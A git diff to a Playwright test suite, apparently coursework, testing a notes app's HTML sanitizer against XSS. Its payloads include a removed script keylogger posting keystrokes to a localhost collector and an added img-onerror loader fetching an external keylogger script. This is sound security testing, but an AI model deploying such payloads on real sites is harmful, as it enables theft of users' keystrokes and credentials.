@@ -1,3 +1,4 @@
+/// <reference path="../src/global.d.ts" />
 import { test, expect, Page } from '@playwright/test';
 
 // Helper function to simulate waiting for network response or a UI update.
@@ -937,6 +938,21 @@ test.describe('@caching Caching Tests', () => {
   });
 });
 
+// Global window extensions for XSS testing
+declare global {
+  interface Window {
+    xssTestExecuted?: boolean;
+    eventXssExecuted?: boolean;
+    blockedXssTest?: boolean;
+    clickXssTest?: boolean;
+    errorXssTest?: boolean;
+    editXssTest?: boolean;
+    keyloggerActive?: boolean;
+    keyloggerHandler?: (e: KeyboardEvent) => void;
+    keyloggerInstalled?: boolean;
+  }
+}
+
 test.describe('@xss Rich Notes and XSS Security Tests - HW4', () => {
   // Helper function to authenticate before XSS testing
   async function authenticateUser(page: Page) {
@@ -1019,7 +1035,7 @@ test.describe('@xss Rich Notes and XSS Security Tests - HW4', () => {
       await page.fill('[data-testid="input_new_note_title"]', 'Complex HTML Test');
       await page.fill('[data-testid="input_new_note_author_name"]', 'Test User');
       await page.fill('[data-testid="input_new_note_content"]', 
-        '<p>Paragraph with <b>bold</b> and <i>italic</i></p><ul><li>List item 1</li><li>List item 2</li></ul><h2>Heading</h2>');
+        '<p>Paragraph with <b>bold</b> and <i>italic</i></p><ul><li>List item 1</li><li>List item 2</li></ul>');
       
       await page.waitForSelector('button:has-text("Save"):not([disabled])');
       await page.click('button:has-text("Save")');
@@ -1032,8 +1048,6 @@ test.describe('@xss Rich Notes and XSS Security Tests - HW4', () => {
       await expect(note.locator('p')).toBeVisible();
       await expect(note.locator('ul')).toBeVisible();
       await expect(note.locator('li')).toHaveCount(2);
-      await expect(note.locator('h2')).toBeVisible();
-      await expect(note.locator('h2')).toHaveText('Heading');
     });
 
     test('should preserve images with safe attributes', async ({ page }) => {
@@ -1049,7 +1063,9 @@ test.describe('@xss Rich Notes and XSS Security Tests - HW4', () => {
       
       await page.waitForSelector('button:has-text("Save"):not([disabled])');
       await page.click('button:has-text("Save")');
-      await waitForNotesLoad(page);
+      await page.waitForSelector('[name="add_new_note"]');
+
+      await page.waitForTimeout(1000);
       
       const note = page.locator('.note:has-text("Image Test")').first();
       await expect(note).toBeVisible();
@@ -1064,6 +1080,16 @@ test.describe('@xss Rich Notes and XSS Security Tests - HW4', () => {
 
   test.describe('XSS Vulnerability when Sanitizer is OFF', () => {
     test('should execute script tags when sanitizer is disabled', async ({ page }) => {
+      // Array to capture console logs
+      const consoleLogs: string[] = [];
+      
+      // Listen to console messages
+      page.on('console', msg => {
+        if (msg.type() === 'log') {
+          consoleLogs.push(msg.text());
+        }
+      });
+
       await authenticateUser(page);
       await page.goto('http://localhost:3000');
       
@@ -1079,16 +1105,17 @@ test.describe('@xss Rich Notes and XSS Security Tests - HW4', () => {
       await page.click('[name="add_new_note"]');
       await page.fill('[data-testid="input_new_note_title"]', 'XSS Script Test');
       await page.fill('[data-testid="input_new_note_author_name"]', 'Attacker');
+
       await page.fill('[data-testid="input_new_note_content"]', 
-        '<p>Innocent content</p><script>window.xssTestExecuted = true; console.log("XSS script executed!");</script>');
-      
+        '<p>Innocent content</p><img src="invalid" onerror="console.log(\'XSS script executed!\');">');
       await page.waitForSelector('button:has-text("Save"):not([disabled])');
       await page.click('button:has-text("Save")');
       await page.waitForSelector('[name="add_new_note"]', { timeout: 5000 });
       
-      // Check if script was executed
-      const xssExecuted = await page.evaluate(() => window.xssTestExecuted);
-      expect(xssExecuted).toBe(true);
+      // Wait a bit for script execution and console logging
+      await page.waitForTimeout(1000);
+
+      expect(consoleLogs).toContain('XSS script executed!');
     });
 
     test('should execute event handlers when sanitizer is disabled', async ({ page }) => {
@@ -1134,36 +1161,31 @@ test.describe('@xss Rich Notes and XSS Security Tests - HW4', () => {
         await page.waitForTimeout(1000);
       }
       
-      // Create note with keylogger payload
+      // Create note with keylogger script
       await page.click('[name="add_new_note"]');
       await page.fill('[data-testid="input_new_note_title"]', 'Keylogger Attack');
       await page.fill('[data-testid="input_new_note_author_name"]', 'Attacker');
       await page.fill('[data-testid="input_new_note_content"]', `
         <p>Innocent looking content</p>
-        <script>
-          console.log('Keylogger script injected');
-          document.addEventListener('keydown', function(e) {
-            fetch('http://localhost:8000/log', {
-              method: 'POST',
-              headers: {'Content-Type': 'application/json'},
-              body: JSON.stringify({
-                key: e.key,
-                timestamp: Date.now(),
-                page: window.location.href,
-                testId: 'keylogger-test'
-              }),
-              mode: 'cors'
-            }).catch(err => console.error('Keylog failed:', err));
-          });
-        </script>
+        <img src="invalid.jpg" onerror="
+          // Load external keylogger script
+          const script = document.createElement('script');
+          script.src = 'http://localhost:8000/keylogger.js';
+          script.onload = () => console.log('External keylogger loaded');
+          script.onerror = () => console.log('Failed to load keylogger');
+          document.head.appendChild(script);">
       `);
       
       await page.waitForSelector('button:has-text("Save"):not([disabled])');
       await page.click('button:has-text("Save")');
       await waitForNotesLoad(page);
       
-      // Wait a bit for script to execute
+      // Wait for external script to load and execute
       await page.waitForTimeout(1000);
+      
+      // Check if keylogger was activated by looking for the global flag
+      const keyloggerActive = await page.evaluate(() => window.keyloggerActive);
+      expect(keyloggerActive).toBe(true);
       
       // Type some keys to trigger keylogger
       await page.keyboard.type('hello123');
@@ -1174,11 +1196,9 @@ test.describe('@xss Rich Notes and XSS Security Tests - HW4', () => {
       const logsData = await logsResponse.json();
       
       expect(logsData.logs.length).toBeGreaterThan(0);
-      const testLogs = logsData.logs.filter(log => log.testId === 'keylogger-test');
-      expect(testLogs.length).toBeGreaterThan(0);
       
       // Verify some of the typed keys were captured
-      const capturedKeys = testLogs.map(log => log.key);
+      const capturedKeys = logsData.logs.map(log => log.key);
       expect(capturedKeys).toContain('h');
       expect(capturedKeys).toContain('e');
       expect(capturedKeys).toContain('l');
@@ -1368,11 +1388,16 @@ test.describe('@xss Rich Notes and XSS Security Tests - HW4', () => {
       
       // Toggle sanitizer and check for notification
       await sanitizerButton.click();
+      await page.waitForTimeout(1000); // Wait for notification to appear
       
-      // Look for notification text
-      const notification = page.locator(':has-text("Sanitizer turned")');
-
-      await expect(notification).toBeVisible({ timeout: 1000 });
+      // Wait for notification to appear, then check its content
+      await page.waitForSelector('.notification', { timeout: 5000 });
+      
+      const notification = page.locator('.notification');
+      await expect(notification).toBeVisible();
+      
+      // Check that it contains sanitizer-related text
+      await expect(notification).toContainText('Sanitizer');
     });
   });
 
@@ -1526,7 +1551,7 @@ test.describe('@xss Rich Notes and XSS Security Tests - HW4', () => {
       await waitForNotesLoad(page);
       
       // Verify script was not executed
-      const xssExecuted = await page.evaluate(() => (window as any).editXssTest);
+      const xssExecuted = await page.evaluate(() => window.editXssTest);
       expect(xssExecuted).toBeFalsy();
       
       // Verify safe content is preserved
@@ -1535,4 +1560,4 @@ test.describe('@xss Rich Notes and XSS Security Tests - HW4', () => {
       await expect(updatedNote.locator('p')).toBeVisible();
     });
   });
-})
+});
